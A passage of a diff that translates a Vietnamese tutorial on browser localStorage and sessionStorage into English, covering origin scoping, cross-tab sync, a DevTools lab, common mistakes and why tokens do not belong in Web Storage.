+If the application stores user-scoped preferences or caches, logout should remove user-scoped keys:
 
     localStorage.removeItem("shop:v1:user-preferences");
     sessionStorage.removeItem("shop:v1:checkout-draft");
 
-Nếu dùng cookie/session phía server, logout cũng phải revoke hoặc kết thúc session ở backend. Xóa một key trong browser không tự hủy session trên server.
+If using server-side cookies/sessions, logout must also revoke or terminate the session on the backend. Deleting a key in the browser does not destroy the server session.
 
-Các tab khác có thể nhận storage event để cập nhật giao diện hoặc chuyển về màn hình đăng nhập. Đây là đồng bộ UI; server vẫn là nguồn xác nhận session đã hết hiệu lực.
+Other tabs may listen for storage events to update the UI or redirect to the login screen. This is UI synchronization; the server remains the authority confirming that the session has expired.
 
-### Tránh lưu dữ liệu của user trước cho user sau
+### Avoid leaking the previous user's data to the next user
 
-Trên thiết bị dùng chung:
+On shared devices:
 
-- Xóa cache và dữ liệu cá nhân khi logout.
-- Namespace dữ liệu theo user ID nếu thực sự cần giữ cache, nhưng không dùng ID làm biện pháp phân quyền.
-- Không hiển thị dữ liệu cũ trước khi xác minh session hiện tại.
-- Cẩn thận với tab cũ vẫn mở sau khi tài khoản đổi.
+- Clear caches and personal data on logout.
+- Namespace data by user ID if caching really needs to persist, but never use IDs as authorization.
+- Do not display stale data before verifying the current session.
+- Be careful with stale tabs left open after an account switch.
 
-## 12. Đồng bộ giữa tab: storage event và BroadcastChannel
+## 12. Synchronizing across tabs: storage event and BroadcastChannel
 
-localStorage phù hợp với đồng bộ đơn giản, ít tần suất. Ví dụ tab khác thay đổi theme:
+`localStorage` is suited for simple, infrequent synchronization. For example, another tab changing the theme:
 
     window.addEventListener("storage", (event) => {
       if (event.key !== "shop:v1:theme") return;
@@ -487,7 +487,7 @@ localStorage phù hợp với đồng bộ đơn giản, ít tần suất. Ví d
       applyTheme(theme);
     });
 
-Nếu cần trao đổi message thường xuyên, payload có cấu trúc hoặc không muốn ghi dữ liệu vào storage, cân nhắc BroadcastChannel:
+If frequent messaging, structured payloads, or avoiding disk writes is needed, consider `BroadcastChannel`:
 
     const channel = new BroadcastChannel("shop-ui");
 
@@ -502,151 +502,151 @@ Nếu cần trao đổi message thường xuyên, payload có cấu trúc hoặc
       applyTheme(event.data.theme);
     });
 
-BroadcastChannel cũng chỉ là kênh giao tiếp giữa các context được phép kết nối theo quy tắc origin/storage partition của browser. Nó không phải kênh xác thực và payload vẫn cần validate.
+`BroadcastChannel` is also simply a communication channel among contexts permitted to connect under browser origin/storage partition rules. It is not an authenticated channel, and payloads still require validation.
 
-Đóng channel khi không còn sử dụng:
+Close the channel when no longer needed:
 
     channel.close();
 
-Không dùng storage event hoặc BroadcastChannel làm nguồn sự thật cho quyền truy cập, số dư, trạng thái thanh toán hay session server.
+Do not use storage events or `BroadcastChannel` as a source of truth for access permissions, balances, payment status, or server sessions.
 
-## 13. Thực hành bằng Chrome DevTools
+## 13. Practicing with Chrome DevTools
 
-Thực hiện trên một ứng dụng local/staging do bạn kiểm soát. Không đưa token thật hoặc dữ liệu cá nhân vào lab.
+Perform this on a local/staging application you control. Do not enter real tokens or personal data into the lab.
 
-### Bước 1 — Quan sát localStorage
+### Step 1 — Inspect localStorage
 
-1. Mở trang HTTPS của ứng dụng.
-2. DevTools → Application → Storage → Local Storage.
-3. Chọn origin hiện tại.
-4. Thêm key test và quan sát giá trị.
-5. Reload trang và xác nhận key còn tồn tại.
+1. Open the application's HTTPS page.
+2. DevTools -> Application -> Storage -> Local Storage.
+3. Select the current origin.
+4. Add a test key and observe the value.
+5. Reload the page and confirm the key persists.
 
-Trong Console:
+In the Console:
 
     localStorage.setItem("lab:message", "hello");
     localStorage.getItem("lab:message");
 
-### Bước 2 — Kiểm tra origin scoping
+### Step 2 — Test origin scoping
 
-1. Mở cùng host ở một path khác.
-2. Xác nhận key vẫn đọc được.
-3. Mở subdomain khác hoặc port khác.
-4. Xác nhận storage area khác.
-5. Thử HTTP và HTTPS trong môi trường test; xác nhận scheme khác nhau tạo storage area khác.
+1. Open the same host at a different path.
+2. Confirm the key is still readable.
+3. Open a different subdomain or different port.
+4. Confirm it uses a different storage area.
+5. Test HTTP and HTTPS in a test environment; confirm different schemes create different storage areas.
 
-Không thay đổi dữ liệu của website production khi làm bài thực hành.
+Do not modify production website data while practicing.
 
-### Bước 3 — So sánh sessionStorage
+### Step 3 — Compare sessionStorage
 
-1. Trong Tab A, ghi sessionStorage key lab:tab.
-2. Reload Tab A và xác nhận key còn.
-3. Mở URL cùng origin trong Tab B độc lập.
-4. Xác nhận Tab B không có key đó.
-5. Đóng Tab A và mở tab mới; xác nhận page session cũ không còn theo hành vi thông thường.
+1. In Tab A, write the `sessionStorage` key `lab:tab`.
+2. Reload Tab A and confirm the key remains.
+3. Open the same-origin URL in an independent Tab B.
+4. Confirm Tab B does not have that key.
+5. Close Tab A and open a new tab; confirm the old page session is gone under normal behavior.
 
-### Bước 4 — Quan sát storage event
+### Step 4 — Observe storage events
 
-Trong hai tab cùng origin, chạy listener ở Tab B:
+In two same-origin tabs, run a listener in Tab B:
 
     window.addEventListener("storage", (event) => {
       console.log(event.key, event.oldValue, event.newValue, event.url);
     });
 
-Ở Tab A:
+In Tab A:
 
     localStorage.setItem("lab:sync", "updated");
 
-Tab B nhận event; Tab A không nhận event cho thao tác do chính nó thực hiện.
+Tab B receives the event; Tab A does not receive an event for its own operation.
 
-Thử removeItem và clear trong một origin lab riêng để quan sát newValue/key.
+Test `removeItem` and `clear` in a dedicated lab origin to observe `newValue`/`key`.
 
-### Bước 5 — Quan sát rủi ro XSS
+### Step 5 — Observe XSS risk
 
-Không chạy payload đánh cắp dữ liệu. Chỉ kiểm tra quyền đọc trong trang lab:
+Do not run data-exfiltration payloads. Simply verify read access in the lab page:
 
     localStorage.setItem("lab:visible", "not-a-secret");
     console.log(localStorage.getItem("lab:visible"));
 
-Quan sát rằng script của trang có thể đọc giá trị. Đây là lý do không lưu credential hoặc bí mật trong Web Storage.
+Observe that page scripts can read the value. This is why credentials or secrets must not be stored in Web Storage.
 
-### Ma trận kiểm thử
+### Test matrix
 
-| Ca kiểm thử | Thiết lập | Kết quả mong đợi |
+| Test case | Setup | Expected result |
 | --- | --- | --- |
-| Cùng origin, khác path | Hai URL cùng scheme/host/port | Dùng chung localStorage |
-| Khác scheme | HTTP và HTTPS | Storage area khác |
-| Khác host | app và admin subdomain | Storage area khác |
-| Khác port | Cùng host, port khác | Storage area khác |
-| Hai tab localStorage | Cùng origin | Thấy dữ liệu chung; tab còn lại nhận storage event |
-| Hai tab sessionStorage | Cùng origin, tab độc lập | Storage area riêng |
-| Reload sessionStorage | Cùng tab | Dữ liệu thường còn |
-| Đóng tab | Kết thúc page session | sessionStorage không còn trong tab mới |
-| Storage bị chặn | Browser policy/private mode phù hợp | Truy cập hoặc ghi có thể ném lỗi |
-| Quota exceeded | Ghi lượng dữ liệu quá lớn trong lab | Bắt lỗi và fallback an toàn |
-| Dữ liệu JSON hỏng | Ghi chuỗi JSON không hợp lệ | Parser từ chối, ứng dụng dùng default |
-| XSS trong origin | Script lab đọc một key test | Script cùng origin có thể đọc storage |
+| Same origin, different path | Two URLs with same scheme/host/port | Share localStorage |
+| Different scheme | HTTP and HTTPS | Different storage areas |
+| Different host | app and admin subdomains | Different storage areas |
+| Different port | Same host, different port | Different storage areas |
+| Two tabs localStorage | Same origin | See shared data; other tab receives storage event |
+| Two tabs sessionStorage | Same origin, independent tabs | Separate storage areas |
+| Reload sessionStorage | Same tab | Data typically persists |
+| Close tab | Page session ends | sessionStorage no longer present in new tab |
+| Blocked storage | Relevant browser policy/private mode | Access or writes may throw errors |
+| Quota exceeded | Write overly large data in lab | Catch error and safely fall back |
+| Corrupted JSON data | Write invalid JSON string | Parser rejects it, app uses default |
+| XSS within origin | Lab script reads a test key | Same-origin script can read storage |
 
-## 14. Sai lầm thường gặp
+## 14. Common mistakes
 
-| Sai lầm | Hậu quả | Cách sửa |
+| Mistake | Consequence | Fix |
 | --- | --- | --- |
-| Nghĩ localStorage chia sẻ giữa subdomain | Đọc nhầm ranh giới origin | Nhớ origin gồm scheme, host và port |
-| Dùng localStorage để lưu session token | XSS có thể đọc và gửi token ra ngoài | Dùng session architecture phù hợp, cân nhắc HttpOnly cookie/BFF |
-| Nghĩ sessionStorage an toàn hơn trước XSS | Script cùng origin vẫn đọc được | Không lưu credential nhạy cảm ở cả hai vùng |
-| Lưu object trực tiếp | Giá trị bị chuyển thành chuỗi không hữu ích | Dùng JSON.stringify/parse và validate |
-| JSON.parse không try/catch | Dữ liệu lỗi làm crash luồng ứng dụng | Xử lý parse error và default |
-| Tin isAdmin trong storage | Người dùng có thể sửa bằng DevTools | Authorization phải do backend quyết định |
-| Dùng clear() trên origin dùng chung | Xóa dữ liệu của ứng dụng khác | Chỉ xóa key có namespace/ownership |
-| Coi storage event là transaction | Race condition và lost update | Dùng backend hoặc IndexedDB transaction |
-| Ghi dữ liệu lớn liên tục | Chặn main thread và làm UI giật | Dùng IndexedDB hoặc cache phù hợp |
-| Không bắt QuotaExceededError | Lỗi lưu trữ lan ra UI | Bọc truy cập và ghi trong try/catch |
-| Dùng storage cho dữ liệu cross-origin | Bị chặn bởi origin boundary | Dùng API có xác thực hoặc message protocol |
-| Tin dữ liệu storage là HTML an toàn | DOM XSS | Validate và dùng textContent/sanitizer |
+| Thinking localStorage is shared across subdomains | Misreading origin boundaries | Remember origin consists of scheme, host, and port |
+| Using localStorage to store session tokens | XSS can read and exfiltrate the token | Use appropriate session architecture, consider HttpOnly cookies/BFF |
+| Thinking sessionStorage is safer against XSS | Same-origin scripts can still read it | Do not store sensitive credentials in either area |
+| Storing objects directly | Value converted to a useless string | Use JSON.stringify/parse and validate |
+| JSON.parse without try/catch | Corrupted data crashes app flows | Handle parse errors and provide defaults |
+| Trusting isAdmin in storage | Users can edit it via DevTools | Authorization must be decided by the backend |
+| Calling clear() on shared origin | Deletes data of other applications | Only delete keys by namespace/ownership |
+| Treating storage events as transactions | Race conditions and lost updates | Use backend or IndexedDB transactions |
+| Writing large data repeatedly | Blocks main thread and causes UI stutter | Use IndexedDB or appropriate caching |
+| Not catching QuotaExceededError | Storage errors propagate to UI | Wrap access and writes in try/catch |
+| Using storage for cross-origin data | Blocked by origin boundary | Use authenticated APIs or message protocols |
+| Trusting stored data as safe HTML | DOM XSS | Validate and use textContent/sanitizer |
 
-## 15. Câu hỏi củng cố
+## 15. Review questions
 
-**Câu 1.** localStorage được chia sẻ theo path hay origin?
+**Question 1.** Is `localStorage` shared by path or by origin?
 
-**Giải đáp:** Theo origin gồm scheme, host và port. Các path khác nhau nhưng cùng origin dùng chung storage area.
+**Answer:** By origin, which consists of scheme, host, and port. Different paths with the same origin share a storage area.
 
-**Câu 2.** Vì sao https://app.example.test không đọc được localStorage của https://admin.example.test?
+**Question 2.** Why can `https://app.example.test` not read `localStorage` of `https://admin.example.test`?
 
-**Giải đáp:** Host khác nhau nên hai URL là hai origin khác nhau. Same-Origin Policy ngăn truy cập storage của origin kia.
+**Answer:** The hosts differ, making the two URLs different origins. The Same-Origin Policy prevents access to the other origin's storage.
 
-**Câu 3.** sessionStorage khác localStorage thế nào?
+**Question 3.** How does `sessionStorage` differ from `localStorage`?
 
-**Giải đáp:** sessionStorage được phân vùng theo origin và top-level browsing context, thường là từng tab/page session; localStorage được chia sẻ giữa các document cùng origin trong cùng storage area và thường tồn tại qua lần mở browser.
+**Answer:** `sessionStorage` is partitioned by origin and top-level browsing context, typically per tab/page session; `localStorage` is shared across same-origin documents in the same storage area and typically persists across browser restarts.
 
-**Câu 4.** Tab ghi localStorage có nhận storage event cho chính thao tác đó không?
+**Question 4.** Does the tab writing to `localStorage` receive a `storage` event for that operation?
 
-**Giải đáp:** Không. Event được gửi tới document khác đang dùng cùng storage area.
+**Answer:** No. Events are dispatched to other documents sharing the same storage area.
 
-**Câu 5.** Vì sao không nên lưu refresh token trong localStorage?
+**Question 5.** Why should refresh tokens not be stored in `localStorage`?
 
-**Giải đáp:** JavaScript cùng origin có thể đọc giá trị. Nếu xảy ra XSS, attacker có thể lấy token và sử dụng ngoài trình duyệt. sessionStorage cũng không loại bỏ rủi ro XSS.
+**Answer:** Same-origin JavaScript can read the value. If XSS occurs, an attacker can extract the token and use it outside the browser. `sessionStorage` does not eliminate XSS risk either.
 
-**Câu 6.** localStorage có bảo đảm transaction khi hai tab cùng tăng counter không?
+**Question 6.** Does `localStorage` guarantee transactions when two tabs increment a counter simultaneously?
 
-**Giải đáp:** Không. Chuỗi đọc-sửa-ghi có thể race và làm mất cập nhật. Dùng storage có transaction hoặc backend cho dữ liệu cần nhất quán.
+**Answer:** No. Read-modify-write sequences can race and lose updates. Use transactional storage or a backend for data requiring consistency.
 
-**Câu 7.** JSON.stringify có làm dữ liệu trong storage an toàn không?
+**Question 7.** Does `JSON.stringify` make data in storage secure?
 
-**Giải đáp:** Không. Nó chỉ serialize dữ liệu. Vẫn phải validate khi đọc và tránh đưa chuỗi không tin cậy vào HTML/code.
+**Answer:** No. It only serializes data. You still must validate upon reading and avoid passing untrusted strings into HTML/code.
 
-## 16. Tổng kết
+## 16. Summary
 
-localStorage lưu cặp key/value dạng chuỗi theo origin và thường tồn tại qua nhiều lần mở trang. sessionStorage cũng theo origin nhưng còn gắn với top-level browsing context, thường là một tab/page session. localStorage có thể hỗ trợ đồng bộ giữa các tab qua storage event; event không gửi về document đã ghi và không cung cấp transaction.
+`localStorage` stores string key/value pairs by origin and typically persists across page loads. `sessionStorage` is also origin-scoped but additionally bound to a top-level browsing context, usually a single tab/page session. `localStorage` can aid cross-tab synchronization via `storage` events; events are not sent back to the writing document and do not provide transactions.
 
-Web Storage là API đồng bộ, có quota và có thể bị chặn bởi browser policy. Hãy dùng nó cho dữ liệu nhỏ, không nhạy cảm như preferences; validate mọi dữ liệu khi đọc, bắt lỗi truy cập và tránh clear toàn bộ storage của origin dùng chung.
+Web Storage is synchronous, subject to quotas, and may be blocked by browser policies. Use it for small, non-sensitive data such as preferences; validate all data on read, catch access errors, and avoid clearing all storage on a shared origin.
 
-Điểm bảo mật quan trọng nhất: bất kỳ JavaScript nào chạy cùng origin, kể cả script do XSS chèn vào, đều có thể đọc và sửa Web Storage. Không lưu password, session ID, access token hoặc refresh token ở localStorage/sessionStorage. Dùng server-side authorization, bảo vệ XSS và chọn session architecture phù hợp; HttpOnly cookie/BFF có thể giảm khả năng đánh cắp credential trực tiếp nhưng vẫn cần CSRF defense và phòng XSS.
+The most important security takeaway: any JavaScript running in the same origin, including scripts injected via XSS, can read and modify Web Storage. Never store passwords, session IDs, access tokens, or refresh tokens in `localStorage`/`sessionStorage`. Enforce server-side authorization, prevent XSS, and choose an appropriate session architecture; `HttpOnly` cookies/BFF can reduce direct credential theft, though CSRF defenses and XSS prevention are still required.
 
-## Tài liệu tham khảo
+## References
 
-1. [WHATWG — HTML Standard: Web storage](https://html.spec.whatwg.org/multipage/webstorage.html): đặc tả Storage, localStorage, sessionStorage và storage event.
-2. [MDN — Web Storage API](https://developer.mozilla.org/en-US/docs/Web/API/Web_Storage_API): khái niệm, phương thức và sự kiện storage.
-3. [MDN — Window.localStorage](https://developer.mozilla.org/en-US/docs/Web/API/Window/localStorage): origin scoping, vòng đời và ngoại lệ truy cập.
-4. [MDN — Window.sessionStorage](https://developer.mozilla.org/en-US/docs/Web/API/Window/sessionStorage): page session, tab scoping và hành vi opener.
-5. [MDN — StorageEvent](https://developer.mozilla.org/en-US/docs/Web/API/StorageEvent): thuộc tính event và cách đồng bộ document.
-6. [OWASP — HTML5 Security Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html): rủi ro lưu session identifier và dữ liệu nhạy cảm trong browser storage.
+1. [WHATWG — HTML Standard: Web storage](https://html.spec.whatwg.org/multipage/webstorage.html): Specification for Storage, localStorage, sessionStorage, and storage events.
+2. [MDN — Web Storage API](https://developer.mozilla.org/en-US/docs/Web/API/Web_Storage_API): Concepts, methods, and storage events.
+3. [MDN — Window.localStorage](https://developer.mozilla.org/en-US/docs/Web/API/Window/localStorage): Origin scoping, lifecycle, and access exceptions.
+4. [MDN — Window.sessionStorage](https://developer.mozilla.org/en-US/docs/Web/API/Window/sessionStorage): Page session, tab scoping, and opener behavior.
+5. [MDN — StorageEvent](https://developer.mozilla.org/en-US/docs/Web/API/StorageEvent): Event properties and document synchronization.
+6. [OWASP — HTML5 Security Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html): Risks of storing session identifiers and sensitive data in browser storage.
